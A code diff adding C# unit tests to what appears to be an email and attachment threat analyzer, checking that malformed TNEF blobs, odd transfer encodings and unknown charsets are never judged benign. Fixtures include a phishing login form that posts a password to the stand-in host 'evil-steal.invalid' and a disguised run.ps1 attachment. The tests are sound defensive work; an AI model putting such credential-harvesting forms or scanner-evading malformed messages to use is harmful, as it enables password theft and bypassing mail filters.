@@ -499,6 +499,72 @@ public sealed class StaticArtifactAnalyzerTests
         byte[] decoy = [.. "LZFu decoy "u8, .. new byte[40]];
         byte[] message = [0x78, 0x9F, 0x3E, 0x22, 1, 0, .. Attribute(0x00069003, decoy), .. Attribute(0x00069002, new byte[14]), .. Attribute(0x00018010, "Offer.msg\0"u8.ToArray())];
         Assert.Equal(ThreatVerdict.Unknown, Analyze("winmail.dat", message).Verdict);
+
+        // Truncated, trailing-garbage, or invalid-level winmail.dat must NEVER look Benign
+        byte[] trunc8 = [0x78, 0x9F, 0x3E, 0x22, 1, 0, 1, 0];
+        var trunc8Result = Analyze("winmail.dat", trunc8);
+        Assert.Equal(ThreatVerdict.Unknown, trunc8Result.Verdict);
+        Assert.Contains(trunc8Result.Findings, AnalysisGap.IsIn);
+
+        byte[] trailing = [0x78, 0x9F, 0x3E, 0x22, 1, 0, .. Attribute(0x00089006, [1, 0, 0, 0]), 2, 0x0F, 0x80, 0x06, 0];
+        var trailingResult = Analyze("winmail.dat", trailing);
+        Assert.Equal(ThreatVerdict.Unknown, trailingResult.Verdict);
+        Assert.Contains(trailingResult.Findings, AnalysisGap.IsIn);
+
+        byte[] badLevel = [0x78, 0x9F, 0x3E, 0x22, 1, 0, 9, .. BitConverter.GetBytes(0x00089006u), .. BitConverter.GetBytes(1), 0, 0, 0];
+        var badLevelResult = Analyze("winmail.dat", badLevel);
+        Assert.Equal(ThreatVerdict.Unknown, badLevelResult.Verdict);
+        Assert.Contains(badLevelResult.Findings, AnalysisGap.IsIn);
+
+        // Appending a trailing garbage byte after a malicious attachment MUST STILL scan the attachment (never downgrade Malicious to Unknown)
+        byte[] maliciousWithTail = [0x78, 0x9F, 0x3E, 0x22, 1, 0, .. Attribute(0x00069002, new byte[14]), .. Attribute(0x00018010, "run.ps1\0"u8.ToArray()), .. Attribute(0x0006800F, script), 0x00];
+        var maliciousTailResult = Analyze("winmail.dat", maliciousWithTail);
+        Assert.Equal(ThreatVerdict.Malicious, maliciousTailResult.Verdict);
+        Assert.Contains(maliciousTailResult.Attachments!, a => a.FileName == "run.ps1");
+        Assert.Contains(maliciousTailResult.Findings, AnalysisGap.IsIn);
+    }
+
+    [Fact]
+    public void MalformedEmailEncodingsAndDuplicateMultipartEncoding_NeverHideAttachmentsOrLookBenign()
+    {
+        // 1. Duplicate Content-Transfer-Encoding (7bit + base64) on multipart/mixed MUST still decode the base64 multipart and unpack login.html
+        var inner = "--inner\r\nContent-Type: text/html; name=\"login.html\"\r\nContent-Disposition: attachment; filename=\"login.html\"\r\n\r\n<html><body><form action=\"https://evil-steal.invalid/post\"><input type=\"password\" name=\"pw\"></form></body></html>\r\n--inner--\r\n";
+        var dupCte = "From: News <news@outside.invalid>\r\nTo: victim@contoso.example\r\nSubject: Weekly digest\r\nMIME-Version: 1.0\r\n" +
+                     "Content-Type: multipart/mixed; boundary=\"inner\"\r\nContent-Transfer-Encoding: 7bit\r\nContent-Transfer-Encoding: base64\r\n\r\n" +
+                     Convert.ToBase64String(Encoding.ASCII.GetBytes(inner)) + "\r\n";
+        var dupResult = Analyze("dup-cte.eml", Encoding.ASCII.GetBytes(dupCte));
+        Assert.NotNull(dupResult.Attachments);
+        Assert.Contains(dupResult.Attachments!, a => a.FileName == "login.html");
+        Assert.True(dupResult.Verdict is ThreatVerdict.Suspicious or ThreatVerdict.Malicious, $"Expected Suspicious/Malicious, got {dupResult.Verdict}");
+
+        // 2. Unrecognized Content-Transfer-Encoding MUST NOT look Benign
+        var unkCte = "From: Sender <s@outside.invalid>\r\nTo: victim@contoso.example\r\nSubject: Hello\r\nMIME-Version: 1.0\r\nContent-Type: text/plain\r\nContent-Transfer-Encoding: x-custom-rot13\r\n\r\nUryyb\r\n";
+        var unkCteResult = Analyze("unk-cte.eml", Encoding.ASCII.GetBytes(unkCte));
+        Assert.Equal(ThreatVerdict.Unknown, unkCteResult.Verdict);
+        Assert.Contains(unkCteResult.Findings, AnalysisGap.IsIn);
+        Assert.Null(unkCteResult.Email?.Fingerprint);
+
+        // 3. Unrecognized charset MUST NOT look Benign
+        var unkCharset = "From: Sender <s@outside.invalid>\r\nTo: victim@contoso.example\r\nSubject: Notice\r\nMIME-Version: 1.0\r\nContent-Type: text/plain; charset=\"x-totally-bogus-999\"\r\n\r\nOrdinary text.\r\n";
+        var unkCharsetResult = Analyze("unk-charset.eml", Encoding.ASCII.GetBytes(unkCharset));
+        Assert.Equal(ThreatVerdict.Unknown, unkCharsetResult.Verdict);
+        Assert.Contains(unkCharsetResult.Findings, AnalysisGap.IsIn);
+        Assert.Null(unkCharsetResult.Email?.Fingerprint);
+
+        // 4. Legitimate international email charset aliases (utf_8, cp1251, win-1252, x-mac-roman, x-windows-949) stay recognized (no false Unknown)
+        foreach (var charset in new[] { "utf_8", "cp1251", "win-1252", "x-mac-roman", "x-windows-949" })
+        {
+            var legit = $"From: Sender <s@outside.invalid>\r\nTo: victim@contoso.example\r\nSubject: Hello\r\nMIME-Version: 1.0\r\nContent-Type: text/plain; charset=\"{charset}\"\r\n\r\nOrdinary note.\r\n";
+            var legitResult = Analyze("legit-cs.eml", Encoding.ASCII.GetBytes(legit));
+            Assert.Equal(ThreatVerdict.Benign, legitResult.Verdict);
+        }
+
+        // 5. Base64 split after '=' with a digit-only second chunk decodes both chunks cleanly (without merging into "Hi4")
+        var digitChunk = Convert.ToBase64String("Hi"u8) + "\r\n" + Convert.ToBase64String([0xD3, 0x5E, 0xB6]); // "SGk=\r\n0162"
+        var b64Split = "From: Sender <s@outside.invalid>\r\nTo: victim@contoso.example\r\nSubject: Split\r\nMIME-Version: 1.0\r\nContent-Type: text/plain; charset=\"iso-8859-1\"\r\nContent-Transfer-Encoding: base64\r\n\r\n" + digitChunk + "\r\n";
+        var parsed = EmailParser.Parse(Encoding.ASCII.GetBytes(b64Split));
+        Assert.Contains("Hi\u00D3^\u00B6", parsed.PlainText, StringComparison.Ordinal);
+        Assert.DoesNotContain("Hi4", parsed.PlainText, StringComparison.Ordinal);
     }
 
     public static TheoryData<string, byte[], string> Tricks => new()
